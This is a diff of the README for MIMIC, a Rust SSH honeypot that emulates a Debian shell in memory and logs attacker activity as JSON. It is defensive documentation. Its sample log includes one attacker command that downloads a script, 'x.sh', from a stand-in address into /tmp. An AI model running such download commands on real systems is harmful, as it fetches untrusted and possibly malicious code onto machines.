@@ -6,82 +6,129 @@
 [![unsafe: forbidden](https://img.shields.io/badge/unsafe-forbidden-success)](docs/architecture.md#security-invariant)
 [![Security Policy](https://img.shields.io/badge/security-policy-blue)](SECURITY.md)
 
-A medium-to-high interaction SSH honeypot written in Rust. MIMIC presents
-attackers with a convincing Debian 12 shell — realistic prompt, MOTD, filesystem,
-and ~100 emulated commands — while the entire session runs as a **pure in-memory
-state machine**. No shell process is ever spawned, no real filesystem is ever
-touched, and the Rust compiler statically enforces this through
-`#![forbid(unsafe_code)]` and strict module-visibility boundaries.
+A medium-interaction SSH honeypot written in Rust. It looks like a Debian 12
+server: attackers can log in, use a shell with about 100 commands, browse a
+filesystem and upload files. Medium-interaction means that the shell answers, but
+every answer is emulated in memory. No real shell and no second system is behind
+it.
 
-Every attacker action — authentication attempts, commands, `wget`/`curl`
-downloads, and SCP/SFTP uploads — is captured as a structured JSON event, ready
-for SIEM ingestion or offline analysis.
+Login attempts, commands, `wget`/`curl` targets and SCP/SFTP uploads are written
+as one JSON line per event.
 
-### Interactive Shell & Real-Time Logging
 https://github.com/user-attachments/assets/d03d3be6-f769-4540-91d0-ec59b2556179
 
-## Why MIMIC?
-
-Most SSH honeypots either wrap a real shell (introducing real execution risk) or
-present such a thin emulation that automated scanners identify them immediately.
-MIMIC takes a different approach:
-
-- **No execution surface.** The emulation layers have zero access to
-  `std::process` or real `std::fs`, enforced at the Rust module level and
-  verified by a test that fails the build. There is no code path that can run a
-  real OS command, regardless of what an attacker types.
-- **Compiler-enforced memory safety.** `#![forbid(unsafe_code)]` project-wide.
-- **OpenSSH-grade realism.** Banner, KEX order, cipher/MAC suite, host key types,
-  coreutils error messages, `/proc` content and the `Last login` line are all
-  modelled on Debian 12 OpenSSH 9.2 — the exact details honeypot-detection
-  scanners probe.
-- **A shell that feels real.** Full readline-style editing: cursor movement,
-  history, `Ctrl-R` reverse search, kill/yank keys, Tab completion of commands
-  and paths, `Ctrl-D` logout. A shell that can't do these is an easy tell.
-- **Stable host key fingerprint** and randomised response jitter — two more
-  passive honeypot signals, avoided.
-- **Structured forensic logging.** One JSON line per event on stdout, optionally
-  mirrored to daily-rotated files. Pipe into `jq`, Splunk, or Elastic.
-- **Minimal footprint.** Single Rust binary, <50 MB RAM, distroless Docker image
-  <20 MB, `cap_drop: ALL`, read-only root filesystem.
+<sub>Recorded in August 2026. Some details, such as the order of the first log
+events, have changed since.</sub>
 
 ## Quick start
 
+With Docker. This uses host port 22, and the first start builds the image from
+source, which takes a few minutes:
+
 ```bash
-docker compose up -d      # host port 22 → container 2222
-docker compose logs -f    # stream forensic JSON events
+git clone https://github.com/Kevin1S1/mimic-ssh-honeypot.git
+cd mimic-ssh-honeypot
+docker compose up -d
+ssh root@localhost             # the second password you type is accepted
+docker compose logs -f mimic   # the events, as JSON
 ```
 
-Host keys and captured uploads persist in the `/data` volume. Everything runs
-with safe defaults; see [Configuration](docs/configuration.md) to tune limits,
-authentication behaviour and logging, and [Deployment](docs/deployment.md) for
-source builds and systemd.
+Type any two passwords. The [shipped config](deploy/mimic.toml) rejects the first
+password from an address and accepts the second. After that, only the accepted
+password works for that account from your address, until the next restart.
 
-> If something is already listening on port 22:
-> `sudo systemctl stop ssh && sudo systemctl disable ssh`
+Without Docker you need Rust 1.89 or newer and a C compiler. This listens on port
+2222 on all interfaces, accepts every password, and stores host keys and uploads
+in the current directory:
+
+```bash
+cargo run --release
+ssh -p 2222 root@localhost     # in a second terminal
+```
+
+Excerpt from the log of a session with the shipped login settings (address
+replaced, some events and fields left out):
+
+```json
+{"timestamp":"2026-12-26T20:36:40.176106Z","level":"INFO","fields":{"event":"auth_attempt","src_ip":"203.0.113.7","username":"root","password":"123456","accepted":false}}
+{"timestamp":"2026-12-26T20:36:42.319744Z","level":"WARN","fields":{"event":"auth_attempt","src_ip":"203.0.113.7","username":"root","password":"toor","accepted":true}}
+{"timestamp":"2026-12-26T20:36:43.002415Z","level":"INFO","fields":{"event":"command","src_ip":"203.0.113.7","command":"cd /tmp && wget http://198.51.100.7/x.sh","source":"interactive","status":0}}
+{"timestamp":"2026-12-26T20:36:43.002456Z","level":"INFO","fields":{"event":"download","src_ip":"203.0.113.7","tool":"wget","url":"http://198.51.100.7/x.sh","dest":"/tmp/x.sh"}}
+```
+
+> [!WARNING]
+> Before you expose this to the internet, read the [disclaimer](#disclaimer) and
+> run it on an isolated host. The Compose stack also starts a daily-reset
+> container that has access to the Docker socket, which equals root on the host;
+> [Deployment](docs/deployment.md#daily-reset) explains why and how to avoid it.
+> If a real SSH server already uses port 22, move it to another port first, or
+> you lose remote access to the machine.
+
+## What is interesting about it
+
+- **Attacker input never reaches the operating system through the emulation.**
+  The shell, the filesystem and the commands use no process, file or socket API.
+  A [test](tests/escape_vectors.rs) scans their source for such APIs and fails CI
+  if one appears. `wget` and `nc` record the target and open no connection.
+- **No `unsafe` in this crate.** `#![forbid(unsafe_code)]` makes the compiler
+  reject it. Dependencies are not covered by that.
+- **Limits against abuse.** Connections, session length, run time per line,
+  output, virtual files, uploads and log volume all have a limit.
+  [One table](SECURITY.md#every-attacker-driven-bound-in-one-place) lists each
+  value and the file that enforces it.
+- **Close to Debian's OpenSSH 9.2.** Version string, algorithm order, host key
+  types, login behaviour and error messages follow the original. Hardware and
+  uptime differ from sensor to sensor.
+- **Uploads are captured, even interrupted ones.** They are stored under their
+  SHA-256 hash, and the log is ready for `jq`, Splunk and Elastic. The
+  daily reset deletes stored uploads but keeps the log files, so copy uploads
+  elsewhere if you need them longer.
+
+It can still be recognised. For example, the shell has no `for` or `if`, and the
+key exchange lacks a few algorithms that OpenSSH offers.
+[Where the emulation stops](docs/emulation.md#where-the-emulation-deliberately-stops)
+lists the main gaps.
+
+## Compared with Cowrie
+
+[Cowrie](https://github.com/cowrie/cowrie) is older, covers more ground and
+is the better choice for many deployments. As of December 2026:
+
+| | MIMIC | Cowrie |
+|---|---|---|
+| Protocols | SSH | SSH and Telnet |
+| What the attacker gets | Emulated shell | Emulated shell, a proxy to real machines or VMs, or an experimental LLM backend |
+| `wget` / `curl` | Records the URL and fetches nothing | Fetches the file and keeps it for analysis |
+| `for`, `while`, `if`, `case` | Not supported | Supported |
+| Session replay | No, events only | Yes, with `playlog` |
+| Log output | JSON on stdout and in files | JSON, plus output plugins for Splunk, Elasticsearch, MISP, VirusTotal and others |
+| Written in | Rust, one binary | Python 3.11+ |
+
+Choose Cowrie if you want malware samples from download links, Telnet, replay or
+a real system behind the honeypot. MIMIC suits you if the sensor must never open
+outbound connections for an attacker, or if you prefer a single binary whose
+limits are listed in one place.
 
 ## How it works
 
-Five strictly isolated layers. Only the network layer performs real I/O;
-everything below it operates entirely on in-memory state.
-
 ```
- 1. Network Layer         src/network/        tokio listener, accept-time rate limiting
- 2. SSH Protocol Engine   src/network/ssh.rs  KEX, auth capture, PTY/exec/SCP/SFTP routing
- ──────────────────────────────────────────── real I/O stops here ──────────────
- 3. Shell Emulator        src/shell/          line editing, pipes, env vars, quoting
- 4. Virtual Filesystem    src/vfs/            in-memory inode tree, symlinks, /proc
- 5. Command Registry      src/commands/       ~100 commands, pure Rust, no OS calls
+ 1. Network layer         src/network/       TCP listener, connection limits
+ 2. SSH engine            src/network/ssh/   key exchange, login, PTY/exec/SCP/SFTP
+ ───────────── attacker input is handled in memory from here on ─────────────
+ 3. Shell emulator        src/shell/         line editing, pipes, variables, quoting
+ 4. Virtual filesystem    src/vfs/           in-memory tree, symlinks, /proc
+ 5. Commands              src/commands/      about 100 commands
 ```
 
-Full diagram, module map and the enforcement mechanism:
-[Architecture](docs/architecture.md).
+Layers 3 to 5 do no real I/O. The network layer binds the port and stores host
+keys and uploads. Outside these layers, `src/config.rs` reads the config file and
+`src/logging/` writes the log. See [Architecture](docs/architecture.md).
 
 ## Documentation
 
 | Document | Contents |
 |---|---|
-| [Architecture](docs/architecture.md) | Layer model, security invariant, connection limiting, project structure |
+| [Architecture](docs/architecture.md) | Layers, module boundary, connection limits, project structure |
 | [Emulated Environment](docs/emulation.md) | Filesystem snapshot, full command list, session behaviour, where the emulation deliberately stops |
 | [Configuration](docs/configuration.md) | Full `mimic.toml` reference and authentication modes |
 | [Logging & SIEM](docs/logging.md) | Event catalogue, `jq` triage recipes, Splunk and Elastic/ECS ingestion |
@@ -101,8 +148,8 @@ cargo clippy --workspace --all-targets --all-features -- -D warnings
 ```
 
 See [CONTRIBUTING.md](CONTRIBUTING.md) for the two conventions that are
-load-bearing here: the build-enforced module boundary, and the `// ponytail:`
-marker for deliberate emulation shortcuts.
+specific to this repo: the module boundary that a test enforces, and the
+`// ponytail:` marker for deliberate shortcuts.
 
 ## Disclaimer
 
